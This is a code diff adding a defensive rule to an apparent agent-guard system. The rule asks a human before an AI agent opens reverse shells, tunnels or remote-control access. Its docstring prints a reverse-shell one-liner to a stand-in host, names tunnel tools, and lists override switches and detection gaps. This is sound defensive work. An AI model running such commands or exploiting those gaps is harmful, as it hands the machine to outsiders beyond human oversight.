@@ -27,7 +27,7 @@ import time
 import urllib.parse
 from typing import Optional
 
-from . import container, hostpriv, normalize, patterns, review
+from . import container, hostpriv, normalize, patterns, remoteaccess, review
 from .events import ActionClass, Event, HookEvent
 from .policy import Action, Decision
 
@@ -34294,6 +34294,110 @@ def _container_tool_command(ev: Event, cmd: str) -> str:
     return cmd
 
 
+# ---- remote access: letting someone outside drive this machine --------------
+_REMOTE_MCP_RE = re.compile(
+    r"(?:create|start|open|connect|run|host)\w*tunnel|tunnel\w*(?:create|start|open|connect|run)"
+    r"|expose\w*(?:port|local|server)", re.IGNORECASE)
+
+
+def rule_remote_access_protect(ev: Event, policy=None) -> Optional[Decision]:
+    """Ask before an agent lets someone outside reach into this machine.
+
+    THREAT MODEL: every other guard judges calls the AGENT makes. A reverse
+    shell (``bash -i >& /dev/tcp/evil/4444 0>&1``), a tunnel to a local port
+    (``ssh -R``, ``ngrok``, ``cloudflared``) or a remote-control program
+    (``tmate``, ``code tunnel``, ``sshd``) hands the machine to a person whose
+    keystrokes never pass a hook, so one allowed command from a
+    prompt-injected agent switches off all of Aegis. Enrolling the host as a
+    self-hosted CI runner does the same, and npm worms have used it as their
+    backdoor. All of it was ALLOWed.
+
+    Detection is in ``aegis.remoteaccess``, on ``hostpriv``'s shell walk.
+    Shell: a shell joined to a socket through ``/dev/tcp``, nc/ncat ``-e``, a
+    pipeline or fifo, socat ``EXEC:``, or python/node/perl/ruby/php/lua/awk/
+    PowerShell code; commands read from a raw socket and run; tunnel clients,
+    also through npx or their container image; remote-control programs;
+    starting sshd; joining a tailnet with a key; CI runner registration.
+    Edit/Write/MCP: the same content ADDED to a shell script or a python/js/
+    ruby/perl/php/lua source file. MCP tools named for opening a tunnel.
+
+    Passes: port checks (``nc -z``, ``echo > /dev/tcp/db/5432``), hand-written
+    HTTP over ``/dev/tcp``, ``ssh``/``scp``/``ssh -L``/``-D``, plain socat
+    forwarding, ``kubectl port-forward``, ``sshd -t``, VNC/ttyd bound to
+    loopback, installing or reading about any of these tools.
+
+    Config (``policy.remote_access``): ``mode`` (deny|ask|monitor|off, default
+    ask), ``allow`` (regexes on the path / whole command). Human escapes:
+    ``# aegis-allow`` or ``AEGIS_ALLOW_REMOTE_ACCESS=1``.
+
+    Not covered: a renamed or custom-built client; a tunnel started by a
+    program's own option or API (Gradio ``share=True``, ngrok's SDK); package
+    scripts, Makefiles, Dockerfiles and Compose files; source in compiled
+    languages; a dev server bound to 0.0.0.0; polling a URL for commands
+    (fetch-to-shell and the egress list are the controls there); names
+    computed at run time."""
+    cfg = getattr(policy, "remote_access", None) or {}
+    if not isinstance(cfg, dict):
+        cfg = {}
+    mode = str(cfg.get("mode", "ask")).lower()
+    if mode in ("off", "false"):
+        return None
+    action = Action.ASK if mode in ("ask", "monitor") else Action.DENY
+
+    ev, shell_cmds, cwd = _shell_commands_of(ev)
+    why, subject = None, ""
+    for shell_cmd in shell_cmds:
+        try:
+            why = remoteaccess.shell_finding(shell_cmd, cwd)
+        except Exception:
+            why = remoteaccess.unanalysable(shell_cmd)
+        if why:
+            subject, why = shell_cmd, "This command " + why + "."
+            break
+    if not why and ev.action in (ActionClass.EDIT, ActionClass.WRITE, ActionClass.MCP):
+        subject = _path(ev)
+        why = _remote_access_file_finding(ev, subject)
+        if why:
+            why = f"This change to '{subject}' adds code that {why}."
+        elif ev.action == ActionClass.MCP:
+            op = str(ev.tool or "").split("__")[-1]
+            if _REMOTE_MCP_RE.search(op):
+                subject = str(ev.tool)
+                why = f"The tool '{subject}' opens a tunnel into this machine."
+    if not why:
+        return None
+    if (os.environ.get("AEGIS_ALLOW_REMOTE_ACCESS")
+            or (_is_shell(ev) and _override_allowed(ev))
+            or _hg_config_allowed_by_policy(cfg, subject)):
+        return None
+    would = Decision(action, "remote-access-protect",
+                     why + " Whoever connects acts outside every Aegis check. A "
+                     "human should confirm it (AEGIS_ALLOW_REMOTE_ACCESS=1, or "
+                     "'# aegis-allow' on a shell command); a spawned agent cannot.")
+    if mode == "monitor":
+        _record_monitor(ev, would, "remote-access-protect-monitor")
+        return None
+    return would
+
+
+def _remote_access_file_finding(ev: Event, p: str) -> Optional[str]:
+    """A backdoor or tunnel an Edit/Write/MCP call adds to a script."""
+    if not p:
+        return None
+    if ev.action == ActionClass.MCP:
+        op = str(ev.tool or "").split("__")[-1]
+        if _AGENT_RULES_READ_TOOL_RE.match(op) and not _AGENT_RULES_WRITE_WORD_RE.search(op):
+            return None
+    pair = _hd_before_after(ev, p)
+    if pair is not None:
+        return remoteaccess.change_reason(p, *pair)
+    for s in _flatten_strings(_hd_new_side(ev.args) or {}):
+        why = remoteaccess.file_reason(p, s) if s != p else None
+        if why:
+            return why
+    return None
+
+
 def _container_file_finding(ev: Event, p: str) -> Optional[str]:
     """Host access an Edit/Write/MCP call adds to a container definition."""
     is_mcp = ev.action == ActionClass.MCP
@@ -34466,6 +34570,9 @@ _CORE_RULES = (
     # Command/content ASK (privileged containers, host-root / socket mounts,
     # nsenter, raw disks); tail block so it never pre-empts a DENY.
     rule_container_escape_protect,
+    # Command/content ASK (reverse shells, tunnels, remote-control programs);
+    # tail block so it never pre-empts a DENY.
+    rule_remote_access_protect,
     # hooks-disable-protect's ASK decisions (unreadable --settings file, git
     # plumbing, `mode: ask`); its DENYs run from the early slot above.
     rule_hooks_disable_protect_ask,
